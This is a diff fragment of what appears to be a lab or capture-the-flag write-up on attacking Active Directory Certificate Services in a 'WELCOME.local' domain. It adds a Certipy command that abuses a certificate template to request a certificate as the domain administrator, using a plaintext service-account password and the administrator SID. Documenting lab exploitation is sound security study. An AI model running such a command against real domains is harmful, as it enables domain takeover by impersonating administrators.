@@ -197,9 +197,10 @@ Certificate Templates
       ESC17                             : Other prerequisites may be required for this to be exploitable. See the wiki for more details.
 
 ```
-## Initial Access 
-## Privilege Escalation 
-## Post Exploitation 
-## Flags 
-## Summary 
-## References
+### Certipy exploit
+
+```
+certipy-ad req -u 'svc_ca@WELCOME.local' -p 'newP@ssword2022' -dc-ip '10.0.30.53' -target 'DC01.WELCOME.LOCAL' -ca 'WELCOME-CA' -template 'Welcome-Template' -upn 'administrator@WELCOME.local' -sid 'S-1-5-21-141921413-1529318470-1830575104-500'
+
+```
+
